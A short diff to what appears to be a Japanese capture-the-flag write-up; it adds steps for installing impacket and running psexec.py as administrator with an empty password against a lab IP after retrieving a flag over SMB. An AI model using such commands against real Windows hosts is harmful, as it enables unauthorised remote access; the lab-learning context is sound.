@@ -85,6 +85,16 @@ smb: \Users\Administrator\Desktop\> get flag.txt
 
 #impacket というpythonライブラリでWindowsにアクセスすることもできる。
 
+まずは、 impacketをインストールする。
 ```text
 $ git clone https://github.com/SecureAuthCorp/impacket.git
+$ cd impacket
+$ python3 ./setup.py install
+```
+
+```text
+┌──(kali㉿kali)-[~/tool/impacket]
+└─$ psexec.py administrator:@10.129.59.146
+
+
 ```
